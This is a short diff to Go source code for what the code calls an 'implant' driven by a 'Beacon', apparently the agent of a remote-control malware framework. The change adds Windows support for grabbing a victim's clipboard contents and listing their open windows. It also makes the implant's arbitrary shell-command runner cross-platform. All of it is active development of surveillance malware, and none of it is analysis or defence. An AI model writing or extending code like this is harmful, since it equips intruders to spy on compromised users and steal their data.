@@ -6,7 +6,6 @@ import (
 	"encoding/json"
 	"fmt"
 	"os"
-	"os/exec"
 	"path/filepath"
 	"runtime"
 	"strconv"
@@ -59,7 +58,7 @@ var (
 // of the session know the list, and a headless session has none.
 func (b *Beacon) taskWindowList(args map[string]any) Outcome {
 	if runtime.GOOS == "windows" {
-		return Outcome{Code: 1, Err: "the window table of this implant needs a POSIX desktop"}
+		return b.taskWindowListWindows()
 	}
 	text, err := runSenses("wmctrl -lp 2>/dev/null")
 	if err == nil {
@@ -177,6 +176,9 @@ func clipboardStatus() string {
 // the session read it.  A machine without them has no clipboard the
 // implant can reach, and the answer says so.
 func readClipboard() (string, error) {
+	if runtime.GOOS == "windows" {
+		return readClipboardWindows()
+	}
 	for _, command := range []string{
 		"xclip -o -selection clipboard 2>/dev/null",
 		"wl-paste --no-newline 2>/dev/null",
@@ -849,7 +851,7 @@ func runSenses(command string) (string, error) {
 func runSensesBytes(command string) ([]byte, error) {
 	ctx, cancel := context.WithTimeout(context.Background(), 30*time.Second)
 	defer cancel()
-	cmd := exec.CommandContext(ctx, "/bin/sh", "-c", command)
+	cmd := shellCommand(ctx, command)
 	out, err := cmd.Output()
 	if err != nil {
 		return out, err
